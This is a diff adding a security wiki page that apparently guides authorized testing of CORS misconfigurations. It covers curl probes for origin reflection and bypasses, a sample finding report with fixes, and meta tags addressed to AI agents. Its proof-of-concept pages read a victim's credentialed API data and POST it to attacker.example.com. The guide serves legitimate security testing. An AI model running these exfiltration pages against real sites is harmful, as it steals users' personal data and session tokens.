@@ -1,0 +1,378 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing CORS Misconfiguration | risks.dev</title>
+<meta name="description" content="Identifying and exploiting Cross-Origin Resource Sharing misconfigurations that allow unauthorized cross-domain data access and credential theft during...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-cors-misconfiguration">
+<meta property="og:title" content="Testing CORS Misconfiguration | risks.dev">
+<meta property="og:description" content="Identifying and exploiting Cross-Origin Resource Sharing misconfigurations that allow unauthorized cross-domain data access and credential theft during...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-cors-misconfiguration">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Testing CORS Misconfiguration</h1>
+<p class="lead">Identifying and exploiting Cross-Origin Resource Sharing misconfigurations that allow unauthorized cross-domain data access and credential theft during security assessments.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During authorized penetration tests when assessing API endpoints for cross-origin access controls</li>
+<li>When testing single-page applications that make cross-origin API requests</li>
+<li>For evaluating whether sensitive data can be exfiltrated from a victim&#39;s browser session</li>
+<li>When assessing microservice architectures with multiple domains sharing data</li>
+<li>During security audits of applications using CORS headers for cross-domain communication</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li><strong>Authorization</strong>: Written penetration testing agreement for the target</li>
+<li><strong>Burp Suite Professional</strong>: For intercepting and modifying Origin headers</li>
+<li><strong>Browser with DevTools</strong>: For observing CORS behavior in real browser context</li>
+<li><strong>Attacker web server</strong>: For hosting CORS exploitation PoC pages</li>
+<li><strong>curl</strong>: For manual CORS header testing</li>
+<li><strong>Python HTTP server</strong>: For hosting exploit pages locally</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-identify-cors-configuration-on-target-endpoints">Step 1: Identify CORS Configuration on Target Endpoints</h3>
+<p>Check all API endpoints for CORS response headers.</p>
+<pre tabindex="0"><code># Test with a foreign Origin header
+curl -s -I \
+  -H &quot;Origin: https://evil.example.com&quot; \
+  &quot;https://api.target.example.com/api/user/profile&quot;
+
+# Check for CORS headers in response:
+# Access-Control-Allow-Origin: https://evil.example.com  (BAD: reflects any origin)
+# Access-Control-Allow-Origin: *  (BAD if with credentials)
+# Access-Control-Allow-Credentials: true  (allows cookies)
+# Access-Control-Allow-Methods: GET, POST, PUT, DELETE
+# Access-Control-Allow-Headers: Authorization, Content-Type
+# Access-Control-Expose-Headers: X-Custom-Header
+
+# Test multiple endpoints
+for endpoint in /api/user/profile /api/user/settings /api/transactions \
+  /api/admin/users /api/account/balance; do
+  echo &quot;=== $endpoint ===&quot;
+  curl -s -I \
+    -H &quot;Origin: https://evil.example.com&quot; \
+    &quot;https://api.target.example.com$endpoint&quot; | \
+    grep -i &quot;access-control&quot;
+  echo
+done</code></pre>
+<h3 id="s-step-2-test-origin-reflection-and-validation-bypass">Step 2: Test Origin Reflection and Validation Bypass</h3>
+<p>Determine how the server validates the Origin header.</p>
+<pre tabindex="0"><code># Test 1: Arbitrary origin reflection
+curl -s -I -H &quot;Origin: https://evil.com&quot; \
+  &quot;https://api.target.example.com/api/user/profile&quot; | grep -i &quot;access-control-allow-origin&quot;
+
+# Test 2: Null origin
+curl -s -I -H &quot;Origin: null&quot; \
+  &quot;https://api.target.example.com/api/user/profile&quot; | grep -i &quot;access-control-allow-origin&quot;
+
+# Test 3: Subdomain matching bypass
+curl -s -I -H &quot;Origin: https://evil.target.example.com&quot; \
+  &quot;https://api.target.example.com/api/user/profile&quot; | grep -i &quot;access-control-allow-origin&quot;
+
+# Test 4: Prefix/suffix matching bypass
+curl -s -I -H &quot;Origin: https://target.example.com.evil.com&quot; \
+  &quot;https://api.target.example.com/api/user/profile&quot; | grep -i &quot;access-control-allow-origin&quot;
+
+curl -s -I -H &quot;Origin: https://eviltarget.example.com&quot; \
+  &quot;https://api.target.example.com/api/user/profile&quot; | grep -i &quot;access-control-allow-origin&quot;
+
+# Test 5: Protocol downgrade
+curl -s -I -H &quot;Origin: http://target.example.com&quot; \
+  &quot;https://api.target.example.com/api/user/profile&quot; | grep -i &quot;access-control-allow-origin&quot;
+
+# Test 6: Special characters in origin
+curl -s -I -H &quot;Origin: https://target.example.com%60.evil.com&quot; \
+  &quot;https://api.target.example.com/api/user/profile&quot; | grep -i &quot;access-control-allow-origin&quot;
+
+# Test 7: Wildcard with credentials check
+curl -s -I -H &quot;Origin: https://evil.com&quot; \
+  &quot;https://api.target.example.com/api/public&quot; | grep -iE &quot;access-control-allow-(origin|credentials)&quot;
+# Wildcard (*) + credentials (true) is invalid per spec but some servers misconfigure</code></pre>
+<h3 id="s-step-3-test-preflight-request-handling">Step 3: Test Preflight Request Handling</h3>
+<p>Assess how the server handles OPTIONS preflight requests.</p>
+<pre tabindex="0"><code># Send preflight request
+curl -s -I -X OPTIONS \
+  -H &quot;Origin: https://evil.example.com&quot; \
+  -H &quot;Access-Control-Request-Method: PUT&quot; \
+  -H &quot;Access-Control-Request-Headers: Authorization, Content-Type&quot; \
+  &quot;https://api.target.example.com/api/user/profile&quot;
+
+# Check:
+# Access-Control-Allow-Methods: should only list needed methods
+# Access-Control-Allow-Headers: should only list needed headers
+# Access-Control-Max-Age: preflight cache duration (long = risky)
+
+# Test if dangerous methods are allowed
+curl -s -I -X OPTIONS \
+  -H &quot;Origin: https://evil.example.com&quot; \
+  -H &quot;Access-Control-Request-Method: DELETE&quot; \
+  &quot;https://api.target.example.com/api/user/profile&quot; | \
+  grep -i &quot;access-control-allow-methods&quot;
+
+# Test if preflight is cached too long
+curl -s -I -X OPTIONS \
+  -H &quot;Origin: https://evil.example.com&quot; \
+  -H &quot;Access-Control-Request-Method: GET&quot; \
+  &quot;https://api.target.example.com/api/user/profile&quot; | \
+  grep -i &quot;access-control-max-age&quot;
+# max-age &gt; 86400 (1 day) allows prolonged abuse after policy change</code></pre>
+<h3 id="s-step-4-craft-cors-exploitation-proof-of-concept">Step 4: Craft CORS Exploitation Proof of Concept</h3>
+<p>Build an HTML page that exploits the CORS misconfiguration to steal data.</p>
+<pre tabindex="0"><code>&lt;!-- cors-exploit.html - Host on attacker server --&gt;
+&lt;html&gt;
+&lt;head&gt;&lt;title&gt;CORS PoC&lt;/title&gt;&lt;/head&gt;
+&lt;body&gt;
+&lt;h1&gt;CORS Exploitation Proof of Concept&lt;/h1&gt;
+&lt;div id=&quot;result&quot;&gt;&lt;/div&gt;
+&lt;script&gt;
+// Exploit: Read victim's profile data cross-origin
+var xhr = new XMLHttpRequest();
+xhr.onreadystatechange = function() {
+  if (xhr.readyState === 4) {
+    // Data successfully stolen cross-origin
+    document.getElementById('result').innerText = xhr.responseText;
+
+    // Exfiltrate to attacker server
+    var exfil = new XMLHttpRequest();
+    exfil.open('POST', 'https://attacker.example.com/collect', true);
+    exfil.setRequestHeader('Content-Type', 'application/json');
+    exfil.send(xhr.responseText);
+  }
+};
+xhr.open('GET', 'https://api.target.example.com/api/user/profile', true);
+xhr.withCredentials = true;  // Include victim's cookies
+xhr.send();
+&lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<pre tabindex="0"><code>&lt;!-- Exploit using fetch API --&gt;
+&lt;script&gt;
+fetch('https://api.target.example.com/api/user/profile', {
+  credentials: 'include'
+})
+.then(response =&gt; response.json())
+.then(data =&gt; {
+  // Steal sensitive data
+  fetch('https://attacker.example.com/collect', {
+    method: 'POST',
+    body: JSON.stringify(data)
+  });
+  console.log('Stolen data:', data);
+});
+&lt;/script&gt;</code></pre>
+<h3 id="s-step-5-exploit-null-origin-vulnerability">Step 5: Exploit Null Origin Vulnerability</h3>
+<p>If <code>Origin: null</code> is allowed, exploit via sandboxed iframes.</p>
+<pre tabindex="0"><code>&lt;!-- null-origin-exploit.html --&gt;
+&lt;html&gt;
+&lt;body&gt;
+&lt;h1&gt;Null Origin CORS Exploit&lt;/h1&gt;
+&lt;!--
+  Sandboxed iframe sends requests with Origin: null
+  If server reflects Access-Control-Allow-Origin: null with credentials,
+  data can be exfiltrated
+--&gt;
+&lt;iframe sandbox=&quot;allow-scripts allow-top-navigation allow-forms&quot;
+  srcdoc=&quot;
+  &lt;script&gt;
+    var xhr = new XMLHttpRequest();
+    xhr.onload = function() {
+      // Send stolen data to parent or attacker server
+      fetch('https://attacker.example.com/collect', {
+        method: 'POST',
+        body: xhr.responseText
+      });
+    };
+    xhr.open('GET', 'https://api.target.example.com/api/user/profile');
+    xhr.withCredentials = true;
+    xhr.send();
+  &lt;/script&gt;
+&quot;&gt;&lt;/iframe&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+
+&lt;!-- Alternative: data: URI for null origin --&gt;
+&lt;!-- Open in browser: data:text/html,&lt;script&gt;...&lt;/script&gt; --&gt;</code></pre>
+<h3 id="s-step-6-test-for-internal-network-access-via-cors">Step 6: Test for Internal Network Access via CORS</h3>
+<p>Check if CORS allows access from internal origins that could be leveraged via XSS.</p>
+<pre tabindex="0"><code># Test internal/development origins
+INTERNAL_ORIGINS=(
+  &quot;http://localhost&quot;
+  &quot;http://localhost:3000&quot;
+  &quot;http://localhost:8080&quot;
+  &quot;http://127.0.0.1&quot;
+  &quot;http://192.168.1.1&quot;
+  &quot;http://10.0.0.1&quot;
+  &quot;https://staging.target.example.com&quot;
+  &quot;https://dev.target.example.com&quot;
+  &quot;https://test.target.example.com&quot;
+)
+
+for origin in &quot;${INTERNAL_ORIGINS[@]}&quot;; do
+  echo -n &quot;$origin: &quot;
+  curl -s -I -H &quot;Origin: $origin&quot; \
+    &quot;https://api.target.example.com/api/user/profile&quot; | \
+    grep -i &quot;access-control-allow-origin&quot; | tr -d '\r'
+  echo
+done
+
+# If internal origins are allowed and have XSS:
+# 1. Find XSS on http://subdomain.target.example.com
+# 2. Use XSS to make CORS request to api.target.example.com
+# 3. Exfiltrate data via the XSS + CORS chain</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Same-Origin Policy</strong></td>
+<td>Browser security model preventing scripts from one origin accessing data from another</td>
+</tr>
+<tr>
+<td><strong>CORS</strong></td>
+<td>Mechanism allowing servers to specify which origins can access their resources</td>
+</tr>
+<tr>
+<td><strong>Origin Reflection</strong></td>
+<td>Server mirrors the request Origin header in the ACAO response header (dangerous)</td>
+</tr>
+<tr>
+<td><strong>Null Origin</strong></td>
+<td>Special origin value from sandboxed iframes, data URIs, and redirects</td>
+</tr>
+<tr>
+<td><strong>Preflight Request</strong></td>
+<td>OPTIONS request sent before certain cross-origin requests to check permissions</td>
+</tr>
+<tr>
+<td><strong>Credentialed Requests</strong></td>
+<td>Cross-origin requests that include cookies, requiring explicit ACAO + ACAC headers</td>
+</tr>
+<tr>
+<td><strong>Wildcard CORS</strong></td>
+<td><code>Access-Control-Allow-Origin: *</code> allows any origin but prohibits credentials</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Burp Suite Professional</strong></td>
+<td>Intercepting requests and modifying Origin headers</td>
+</tr>
+<tr>
+<td><strong>CORScanner</strong></td>
+<td>Automated CORS misconfiguration scanner (<code>pip install corscanner</code>)</td>
+</tr>
+<tr>
+<td><strong>cors-scanner</strong></td>
+<td>Node.js-based CORS testing tool</td>
+</tr>
+<tr>
+<td><strong>Browser DevTools</strong></td>
+<td>Monitoring CORS errors and network requests in real browser context</td>
+</tr>
+<tr>
+<td><strong>Python http.server</strong></td>
+<td>Hosting CORS exploit PoC pages</td>
+</tr>
+<tr>
+<td><strong>OWASP ZAP</strong></td>
+<td>Automated CORS misconfiguration detection</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-1-full-origin-reflection">Scenario 1: Full Origin Reflection</h3>
+<p>The API reflects any Origin header in <code>Access-Control-Allow-Origin</code> with <code>Access-Control-Allow-Credentials: true</code>. Any website can read authenticated API responses, stealing user data.</p>
+<h3 id="s-scenario-2-null-origin-allowed">Scenario 2: Null Origin Allowed</h3>
+<p>The server allows <code>Origin: null</code> with credentials. Using a sandboxed iframe, an attacker page sends credentialed requests to the API and reads the response data.</p>
+<h3 id="s-scenario-3-subdomain-wildcard-trust">Scenario 3: Subdomain Wildcard Trust</h3>
+<p>The CORS policy allows <code>*.target.example.com</code>. An attacker finds XSS on <code>forum.target.example.com</code> and uses it to make cross-origin requests to <code>api.target.example.com</code>, stealing user data through the trusted subdomain.</p>
+<h3 id="s-scenario-4-regex-bypass-on-origin-validation">Scenario 4: Regex Bypass on Origin Validation</h3>
+<p>The server uses regex <code>target\.example\.com</code> to validate origins, but fails to anchor the regex. <code>attackertarget.example.com</code> matches and is allowed access.</p>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## CORS Misconfiguration Finding
+
+**Vulnerability**: CORS Origin Reflection with Credentials
+**Severity**: High (CVSS 8.1)
+**Location**: All /api/* endpoints on api.target.example.com
+**OWASP Category**: A01:2021 - Broken Access Control
+
+### CORS Configuration Observed
+| Header | Value |
+|--------|-------|
+| Access-Control-Allow-Origin | [Reflects request Origin] |
+| Access-Control-Allow-Credentials | true |
+| Access-Control-Allow-Methods | GET, POST, PUT, DELETE |
+| Access-Control-Expose-Headers | X-Auth-Token |
+
+### Origin Validation Results
+| Origin Tested | Reflected | Credentials |
+|---------------|-----------|-------------|
+| https://evil.com | Yes | Yes |
+| null | Yes | Yes |
+| http://localhost | Yes | Yes |
+| https://evil.target.example.com | Yes | Yes |
+
+### Impact
+- Any website can read authenticated API responses in victim's browser
+- User profile data (email, phone, address) exfiltrable
+- Session tokens exposed via X-Auth-Token header
+- CSRF protection bypassed (attacker can read and submit anti-CSRF tokens)
+
+### Recommendation
+1. Implement a strict allowlist of trusted origins
+2. Never reflect arbitrary Origin values in Access-Control-Allow-Origin
+3. Do not allow Origin: null with credentials
+4. Validate origins with exact string matching, not regex substring matching
+5. Set Access-Control-Max-Age to a reasonable value (600 seconds)</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-cors-misconfiguration</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083, T1003</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-professional">Burp Suite Professional</a>, <a href="/wiki/security-tools#t-corscanner">CORScanner</a>, <a href="/wiki/security-tools#t-cors-scanner">cors-scanner</a>, <a href="/wiki/security-tools#t-browser-devtools">Browser DevTools</a>, <a href="/wiki/security-tools#t-python-http-server">Python http.server</a>, <a href="/wiki/security-tools#t-owasp-zap">OWASP ZAP</a></li>
+<li><a href="/skills/testing-cors-misconfiguration/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/exploiting-http-request-smuggling">Exploiting HTTP Request Smuggling</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-idor-vulnerabilities">Exploiting IDOR Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-server-side-request-forgery">Exploiting Server-Side Request Forgery</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-websocket-vulnerabilities">Exploiting WebSocket Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-csrf-attack-simulation">Performing CSRF Attack Simulation</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
